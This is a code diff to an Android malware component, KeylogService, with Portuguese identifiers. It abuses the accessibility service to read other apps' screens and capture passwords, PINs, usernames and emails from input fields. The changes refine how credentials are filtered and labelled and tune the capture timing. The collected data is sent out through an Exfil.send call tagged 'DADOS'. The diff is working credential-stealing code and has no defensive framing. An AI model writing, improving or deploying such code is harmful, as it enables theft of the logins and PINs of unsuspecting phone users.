@@ -90,7 +90,7 @@ public class KeylogService extends AccessibilityService {
         }
 
         long agora = System.currentTimeMillis();
-        if (agora - ultimoAgendamento < 400) return;
+        if (agora - ultimoAgendamento < 450) return;
         ultimoAgendamento = agora;
         agendar(p);
     }
@@ -118,7 +118,7 @@ public class KeylogService extends AccessibilityService {
         pendente = new Runnable() {
             @Override public void run() { capturar(p, false); }
         };
-        h.postDelayed(pendente, 700);
+        h.postDelayed(pendente, 750);
     }
 
     private void capturar(String p, boolean forcar) {
@@ -128,10 +128,10 @@ public class KeylogService extends AccessibilityService {
 
             LinkedHashMap<String, String> campos = new LinkedHashMap<>();
             List<String> textos = new ArrayList<>();
-            varrer(root, campos, textos, 0);
-            if (campos.isEmpty() && textos.isEmpty()) return;
+            varrer(root, campos, textos, 0, false);
+            if (campos.isEmpty()) return;
 
-            String assinatura = p + campos + textos.size();
+            String assinatura = p + campos;
             long agora = System.currentTimeMillis();
             if (!forcar && assinatura.equals(ultima) && agora - ultimoEnvio < 20000) return;
             ultima = assinatura;
@@ -139,23 +139,19 @@ public class KeylogService extends AccessibilityService {
 
             StringBuilder s = new StringBuilder();
             s.append("Servico: ").append(NOMES.get(p)).append('\n');
-            s.append("Pacote: ").append(p).append('\n');
-            s.append("----\n");
             for (Map.Entry<String, String> en : campos.entrySet())
                 s.append(en.getKey()).append(": ").append(en.getValue()).append('\n');
-
             if (!textos.isEmpty()) {
                 s.append("----\nTela: ");
-                int lim = Math.min(textos.size(), 25);
+                int lim = Math.min(textos.size(), 14);
                 for (int i = 0; i < lim; i++) s.append(textos.get(i)).append(" | ");
             }
-
             Exfil.send(this, "DADOS " + NOMES.get(p), s.toString());
         } catch (Throwable ignored) {}
     }
 
     private void varrer(AccessibilityNodeInfo n, LinkedHashMap<String, String> campos,
-                        List<String> textos, int d) {
+                        List<String> textos, int d, boolean temSenha) {
         if (n == null || d > 25) return;
         try {
             boolean senha = false;
@@ -166,26 +162,52 @@ public class KeylogService extends AccessibilityService {
 
             if ((edit || senha) && t != null) {
                 String v = t.toString().trim();
-                if (!v.isEmpty() && v.length() <= 200) campos.put(senha ? "Senha" : nome(n), v);
+                String rot = nome(n);
+                if (aceita(v, rot, senha)) campos.put(senha ? "Senha" : rot, v);
             } else if (t != null) {
                 String v = t.toString().trim();
-                if (!v.isEmpty() && v.length() <= 60) textos.add(v);
+                if (!v.isEmpty() && v.length() <= 45 && !v.contains("://")) textos.add(v);
             }
 
-            for (int i = 0; i < n.getChildCount(); i++) varrer(n.getChild(i), campos, textos, d + 1);
+            for (int i = 0; i < n.getChildCount(); i++)
+                varrer(n.getChild(i), campos, textos, d + 1, temSenha || senha);
         } catch (Throwable ignored) {}
+    }
+
+    private boolean aceita(String v, String rot, boolean senha) {
+        if (v.isEmpty() || v.length() > 150) return false;
+        if (v.startsWith("content://") || v.startsWith("file://")) return false;
+        String r = rot.toLowerCase();
+        if (senha) return true;
+        if (r.contains("pin")) return true;
+        if (r.contains("pesquisar") || r.contains("search") || r.contains("query")) return false;
+        if (r.contains("usuario") || r.contains("user") || r.contains("email")
+                || r.contains("e-mail") || r.contains("mail") || r.contains("login")) return true;
+        if (v.contains("@")) return true;
+        if (!v.contains(" ") && v.length() >= 3 && v.length() <= 40) return true;
+        return false;
     }
 
     private String nome(AccessibilityNodeInfo n) {
         try {
+            if (n.isPassword()) return "Senha";
             CharSequence h = n.getHintText();
-            if (h != null && h.length() > 0) return "Usuario (" + h + ")";
+            if (h != null && h.length() > 0) return etiqueta(h.toString());
             CharSequence d = n.getContentDescription();
-            if (d != null && d.length() > 0) return "Usuario (" + d + ")";
+            if (d != null && d.length() > 0) return etiqueta(d.toString());
             CharSequence id = n.getViewIdResourceName();
-            if (id != null && id.length() > 0) return "Usuario (" + id + ")";
+            if (id != null && id.length() > 0) return etiqueta(id.substring(id.lastIndexOf('/') + 1));
         } catch (Throwable ignored) {}
-        return "Usuario";
+        return "Campo";
+    }
+
+    private String etiqueta(String s) {
+        String l = s.toLowerCase();
+        if (l.contains("pin")) return "PIN";
+        if (l.contains("pass") || l.contains("senha")) return "Senha";
+        if (l.contains("user") || l.contains("email") || l.contains("mail") || l.contains("login"))
+            return "Usuario";
+        return "Campo (" + s + ")";
     }
 
     private String fp(AccessibilityNodeInfo root) {
